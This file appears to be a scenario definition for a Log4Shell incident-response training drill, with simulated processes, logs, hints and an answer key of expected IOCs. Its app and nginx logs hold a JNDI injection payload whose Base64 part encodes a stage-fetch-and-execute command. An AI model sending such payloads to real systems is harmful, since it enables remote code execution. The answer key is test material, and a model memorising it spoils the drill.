@@ -1,0 +1,336 @@
+world:
+  id: drill4-log4shell
+  title: "Drill 4: Log4Shell JNDI Exploit (CVE-2021-44228)"
+  act: 4
+  difficulty: intermediate
+  category: DFIR / AppSec
+  estimated_minutes: 18
+  hostname: billing-api-04
+  default_user: analyst
+  default_uid: 1000
+  default_gid: 1000
+  home_dir: /home/analyst
+  boot_time: 2021-12-10T00:00:00Z
+  motd: |
+    ================================================================
+      BILLING-API-04 — APPLICATION SECURITY INCIDENT RESPONSE
+      Outbound C2 beacon suspected from Java billing service.
+    ================================================================
+    Read ~/README.txt and review /var/log/billing/app.log.
+  brief: >-
+    INCIDENT TICKET — Egress monitoring flagged suspicious outbound traffic from
+    billing-api-04 shortly after a malformed JNDI lookup appeared in application
+    logs. Trace the attacker IP, LDAP endpoint, decoded C2 server, and rogue
+    child process PID, then terminate only the rogue worker while keeping
+    PostgreSQL and the Java billing API online.
+  env:
+    PATH: /bin:/usr/bin
+    HOME: /home/analyst
+    USER: analyst
+    SHELL: /bin/sh
+    TERM: xterm-256color
+  hints:
+    - level: 1
+      title: Locate the JNDI lookup in application and proxy logs
+      body: "Use `grep -i jndi /var/log/billing/app.log` and check `/var/log/nginx/access.log` to correlate the attacker source IP with the LDAP lookup URL."
+    - level: 2
+      title: Decode the Base64 command stage
+      body: "Extract the Base64 segment after `Base64/` in the LDAP path and decode it with `echo '<b64>' | base64 -d` to reveal the secondary C2 address and dropped binary."
+    - level: 3
+      title: Isolate and terminate the rogue child process
+      body: "Inspect `ps` and `ss -tunap` to find the unauthorized child process spawned under the Java service, then run `kill <pid>` without stopping `java` or `postgres`."
+  report_fields:
+    - id: attacker_ip
+      label: Attacker IP address
+      placeholder: "e.g. 203.0.113.10"
+    - id: ldap_endpoint
+      label: Malicious LDAP endpoint
+      placeholder: "e.g. ldap://203.0.113.10:1389"
+    - id: decoded_c2
+      label: Decoded C2 endpoint
+      placeholder: "e.g. 198.51.100.10:8443"
+    - id: rogue_pid
+      label: Rogue child process PID
+      placeholder: "e.g. 999"
+  evaluation:
+    iocs:
+      - field_id: attacker_ip
+        label: Attacker IP address
+        expected: ["203.0.113.142"]
+      - field_id: ldap_endpoint
+        label: Malicious LDAP endpoint
+        match_mode: contains
+        expected:
+          - "203.0.113.142:1389"
+          - "ldap://203.0.113.142:1389"
+      - field_id: decoded_c2
+        label: Decoded C2 endpoint
+        match_mode: case_insensitive
+        expected:
+          - "198.51.100.209:8443"
+          - "https://198.51.100.209:8443"
+      - field_id: rogue_pid
+        label: Rogue child process PID
+        expected: ["684"]
+    required_killed_pids: [684]
+    protected_pids: [1, 112, 210, 318, 501]
+
+processes:
+  - pid: 1
+    ppid: 0
+    uid: 0
+    user: root
+    tty: "?"
+    state: Ss
+    start_time: 2021-12-10T00:00:00Z
+    command: "/sbin/init"
+    protected: true
+  - pid: 112
+    ppid: 1
+    uid: 0
+    user: root
+    tty: "?"
+    state: Ss
+    start_time: 2021-12-10T00:00:04Z
+    command: "/usr/sbin/sshd -D"
+    protected: true
+  - pid: 210
+    ppid: 1
+    uid: 108
+    user: postgres
+    tty: "?"
+    state: Ss
+    start_time: 2021-12-10T00:00:08Z
+    command: "/usr/lib/postgresql/13/bin/postgres -D /var/lib/postgresql/13/main"
+    protected: true
+  - pid: 318
+    ppid: 1
+    uid: 1004
+    user: billing
+    tty: "?"
+    state: Sl
+    start_time: 2021-12-10T00:00:15Z
+    command: "java -jar /opt/billing/billing-api.jar"
+    protected: true
+  - pid: 684
+    ppid: 318
+    uid: 1004
+    user: billing
+    tty: "?"
+    state: Sl
+    start_time: 2021-12-10T06:42:19Z
+    command: "/var/tmp/.jndi_worker --c2 198.51.100.209:8443"
+    protected: false
+  - pid: 501
+    ppid: 112
+    uid: 1000
+    user: analyst
+    tty: pts/0
+    state: Ss
+    start_time: 2021-12-10T07:00:00Z
+    command: "-sh"
+    protected: true
+
+sockets:
+  - pid: 112
+    proto: tcp
+    program: sshd
+    state: LISTEN
+    local_addr: "0.0.0.0:22"
+    remote_addr: ""
+  - pid: 210
+    proto: tcp
+    program: postgres
+    state: LISTEN
+    local_addr: "127.0.0.1:5432"
+    remote_addr: ""
+  - pid: 318
+    proto: tcp
+    program: java
+    state: LISTEN
+    local_addr: "0.0.0.0:8080"
+    remote_addr: ""
+  - pid: 684
+    proto: tcp
+    program: .jndi_worker
+    state: ESTABLISHED
+    local_addr: "10.60.4.14:53412"
+    remote_addr: "198.51.100.209:8443"
+
+files:
+  - path: /
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T00:00:00Z
+  - path: /etc
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T00:00:00Z
+  - path: /etc/hostname
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T00:00:00Z
+    content: |
+      billing-api-04
+  - path: /etc/passwd
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T00:00:00Z
+    content: |
+      root:x:0:0:root:/root:/bin/sh
+      syslog:x:101:103::/home/syslog:/bin/false
+      postgres:x:108:113:PostgreSQL administrator:/var/lib/postgresql:/bin/sh
+      analyst:x:1000:1000:DFIR Analyst:/home/analyst:/bin/sh
+      billing:x:1004:1004:Billing API Service:/opt/billing:/bin/false
+      nobody:x:65534:65534:nobody:/nonexistent:/bin/false
+  - path: /etc/group
+    type: file
+    mode: "0644"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T00:00:00Z
+    content: |
+      root:x:0:
+      adm:x:4:syslog,analyst
+      postgres:x:113:
+      analyst:x:1000:
+      billing:x:1004:
+  - path: /home
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T00:00:00Z
+  - path: /home/analyst
+    type: dir
+    mode: "0750"
+    uid: 1000
+    gid: 1000
+    mtime: 2021-12-10T07:00:00Z
+  - path: /home/analyst/README.txt
+    type: file
+    mode: "0644"
+    uid: 1000
+    gid: 1000
+    mtime: 2021-12-10T07:00:00Z
+    content: |
+      INCIDENT BRIEF — BILLING-API-04 (CVE-2021-44228)
+      1. Inspect /var/log/billing/app.log and /var/log/nginx/access.log for
+         obfuscated JNDI lookup strings.
+      2. Decode the Base64 payload embedded in the LDAP path to identify the
+         secondary C2 server and dropped artifact in /var/tmp.
+      3. Inspect running processes (ps) and sockets (ss -tunap), then terminate
+         the rogue child process while preserving java and postgres.
+  - path: /opt
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T00:00:00Z
+  - path: /opt/billing
+    type: dir
+    mode: "0755"
+    uid: 1004
+    gid: 1004
+    mtime: 2021-12-10T00:00:00Z
+  - path: /opt/billing/billing-api.jar
+    type: file
+    mode: "0644"
+    uid: 1004
+    gid: 1004
+    mtime: 2021-12-10T00:00:00Z
+    content: |
+      # Simulated JAR manifest metadata (log4j-core 2.14.1)
+      Implementation-Title: billing-api
+      Implementation-Version: 2.4.0
+      Log4j-Core-Version: 2.14.1
+  - path: /opt/billing/log4j2.xml
+    type: file
+    mode: "0644"
+    uid: 1004
+    gid: 1004
+    mtime: 2021-12-10T00:00:00Z
+    content: |
+      <Configuration status="WARN">
+        <Appenders>
+          <File name="AppLog" fileName="/var/log/billing/app.log">
+            <PatternLayout pattern="%d{ISO8601} %-5p [%t] %c{1}: %m%n"/>
+          </File>
+        </Appenders>
+        <Loggers>
+          <Root level="info"><AppenderRef ref="AppLog"/></Root>
+        </Loggers>
+      </Configuration>
+  - path: /var
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T00:00:00Z
+  - path: /var/log
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T06:45:00Z
+  - path: /var/log/billing
+    type: dir
+    mode: "0755"
+    uid: 1004
+    gid: 4
+    mtime: 2021-12-10T06:45:00Z
+  - path: /var/log/billing/app.log
+    type: file
+    mode: "0640"
+    uid: 0
+    gid: 4
+    mtime: 2021-12-10T06:45:00Z
+    content: |
+      2021-12-10T06:40:01Z INFO  [http-nio-8080-exec-1] InvoiceController: GET /api/v1/invoices/1042 status=200 client=10.60.4.2
+      2021-12-10T06:41:12Z INFO  [http-nio-8080-exec-2] HealthController: GET /api/v1/health status=200 client=10.60.4.2
+      2021-12-10T06:42:17Z WARN  [http-nio-8080-exec-3] AuthHeaderFilter: Unrecognized X-Api-Version header from 203.0.113.142: ${jndi:ldap://203.0.113.142:1389/Basic/Command/Base64/U1RBR0VfRkVUQ0g9aHR0cHM6Ly8xOTguNTEuMTAwLjIwOTo4NDQzL3N0YWdlLmJpbiBPVVRQVVQ9L3Zhci90bXAvLmpuZGlfd29ya2VyIEVYRUM9Ii92YXIvdG1wLy5qbmRpX3dvcmtlciAtLWMyIDE5OC41MS4xMDAuMjA5Ojg0NDMiCg==}
+      2021-12-10T06:42:18Z ERROR [http-nio-8080-exec-3] JndiLookup: Remote class reference resolved via ldap://203.0.113.142:1389
+      2021-12-10T06:42:19Z WARN  [http-nio-8080-exec-3] ProcessMonitor: Child process 684 spawned by billing-api (pid 318)
+      2021-12-10T06:44:05Z INFO  [http-nio-8080-exec-4] InvoiceController: GET /api/v1/invoices/1043 status=200 client=10.60.4.2
+  - path: /var/log/nginx
+    type: dir
+    mode: "0755"
+    uid: 0
+    gid: 4
+    mtime: 2021-12-10T06:45:00Z
+  - path: /var/log/nginx/access.log
+    type: file
+    mode: "0640"
+    uid: 0
+    gid: 4
+    mtime: 2021-12-10T06:45:00Z
+    content: |
+      10.60.4.2 - - [10/Dec/2021:06:40:01 +0000] "GET /api/v1/invoices/1042 HTTP/1.1" 200 842 "-" "BillingUI/2.4"
+      10.60.4.2 - - [10/Dec/2021:06:41:12 +0000] "GET /api/v1/health HTTP/1.1" 200 18 "-" "ConsulHealth/1.9"
+      203.0.113.142 - - [10/Dec/2021:06:42:17 +0000] "GET /api/v1/login HTTP/1.1" 401 64 "-" "Mozilla/5.0" "X-Api-Version=${jndi:ldap://203.0.113.142:1389/Basic/Command/Base64/U1RBR0VfRkVUQ0g9aHR0cHM6Ly8xOTguNTEuMTAwLjIwOTo4NDQzL3N0YWdlLmJpbiBPVVRQVVQ9L3Zhci90bXAvLmpuZGlfd29ya2VyIEVYRUM9Ii92YXIvdG1wLy5qbmRpX3dvcmtlciAtLWMyIDE5OC41MS4xMDAuMjA5Ojg0NDMiCg==}"
+      10.60.4.2 - - [10/Dec/2021:06:44:05 +0000] "GET /api/v1/invoices/1043 HTTP/1.1" 200 910 "-" "BillingUI/2.4"
+  - path: /var/tmp
+    type: dir
+    mode: "0777"
+    uid: 0
+    gid: 0
+    mtime: 2021-12-10T06:42:19Z
+  - path: /var/tmp/.jndi_worker
+    type: file
+    mode: "0755"
+    uid: 1004
+    gid: 1004
+    mtime: 2021-12-10T06:42:19Z
+    content: |
+      #!/bin/sh
+      # Simulated Log4Shell post-exploitation worker (training artifact)
+      C2_ENDPOINT="https://198.51.100.209:8443"
+      echo "simulated worker telemetry -> ${C2_ENDPOINT}" >/dev/null
